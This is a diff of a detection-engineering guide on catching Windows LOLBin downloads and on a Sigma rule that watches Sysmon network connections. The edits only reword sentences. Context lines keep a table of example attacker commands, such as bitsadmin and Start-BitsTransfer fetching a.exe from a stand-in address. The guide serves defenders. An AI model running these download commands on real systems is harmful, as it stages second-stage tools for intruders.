@@ -13,7 +13,7 @@ attack: ["T1105", "T1197", "T1218.005"]
 
 ## Downloads without a browser
 
-Once an operator has a shell, the next step is usually to fetch a second-stage tool, and doing it with a binary Windows already ships keeps them off the "new executable" alerts. The tools differ in how much they show you. `certutil` and `curl` make the connection themselves, `mshta` fetches and runs an HTA in one go, and `bitsadmin` or PowerShell's `Start-BitsTransfer` only queue a job that the BITS service runs later from `svchost.exe`.
+Once an operator has a shell, the next step is usually to fetch a second-stage tool, and doing it with a binary Windows already ships keeps them off the "new executable" alerts. Each of these tools shows you a different amount. `certutil` and `curl` make the connection themselves, `mshta` fetches and runs an HTA in one go, and `bitsadmin` or PowerShell's `Start-BitsTransfer` only queue a job that the BITS service runs later from `svchost.exe`.
 
 | Tool | Typical command | Process that connects | Best evidence |
 | --- | --- | --- | --- |
@@ -23,7 +23,7 @@ Once an operator has a shell, the next step is usually to fetch a second-stage t
 | `bitsadmin.exe` | `bitsadmin /transfer j /download http://203.0.113.9/a.exe C:\Users\Public\a.exe` | `svchost.exe` (BITS) | BITS-Client event 16403 with `RemoteName` |
 | PowerShell | `Start-BitsTransfer -Source http://203.0.113.9/a.exe` | `svchost.exe` (BITS) | BITS-Client event 16403 |
 
-The command line is written by the operator, so every rule that reads it is a rule they can study and step around. The connection is made by the operating system on their behalf, and the process name on it is much harder to change.
+The operator writes the command line, so every rule you write on it is a rule they can study and step around. The operating system makes the connection on their behalf, and the process name on it is much harder to change.
 
 ## Common rule failures
 
@@ -61,9 +61,9 @@ The config file and the split string both get through, and an operator can produ
 
 ## How to fix it
 
-Both missed downloads still connect to `203.0.113.9`, and Sysmon event 3 records that connection with the `Image` that made it. The fixed rule watches the connections instead of the arguments, which is the idea behind SigmaHQ's [Uncommon Network Connection Initiated By Certutil.EXE](https://github.com/SigmaHQ/sigma/blob/master/rules/windows/network_connection/net_connection_win_certutil_initiated_connection.yml), widened to the other download-capable LOLBins and limited to addresses outside the private ranges.
+Both missed downloads still connect to `203.0.113.9`, and Sysmon event 3 records that connection with the `Image` that made it. Your fixed rule watches the connections instead of the arguments, which is the idea behind SigmaHQ's [Uncommon Network Connection Initiated By Certutil.EXE](https://github.com/SigmaHQ/sigma/blob/master/rules/windows/network_connection/net_connection_win_certutil_initiated_connection.yml), widened to the other download-capable LOLBins and limited to addresses outside the private ranges.
 
-Contoso's monitoring agent runs `curl.exe` against a public status page every five minutes, so the filter excludes `curl.exe` connections only when its parent is the agent, by full path. The last event is an operator who runs `curl.exe` from a shell, and it still fires.
+If your monitoring agent runs `curl.exe` against a public status page every five minutes, the filter excludes `curl.exe` connections only when its parent is the agent, by full path. The last event is an operator who runs `curl.exe` from a shell, and it still fires.
 
 ```sigma live targets="splunk,esql@ecs_windows" focus="7-23"
 title: LOLBin connects to an external address
@@ -130,7 +130,7 @@ The renamed copy is the row to fix first, because it is the cheapest move for th
 
 ## Severity
 
-Run the connection rule at high, since on a workstation `mshta.exe` or `rundll32.exe` reaching an external address is usually hostile, and `certutil.exe` outside revocation checks is close behind. `curl.exe` is noisier because developers use it, so on developer machines split it into its own rule at medium and leave the others at high.
+You should run the connection rule at high, since on a workstation `mshta.exe` or `rundll32.exe` reaching an external address is usually hostile, and `certutil.exe` outside revocation checks is close behind. `curl.exe` is noisier because developers use it, so on developer machines you'll want to split it into its own rule at medium and leave the others at high.
 
 ## References
 
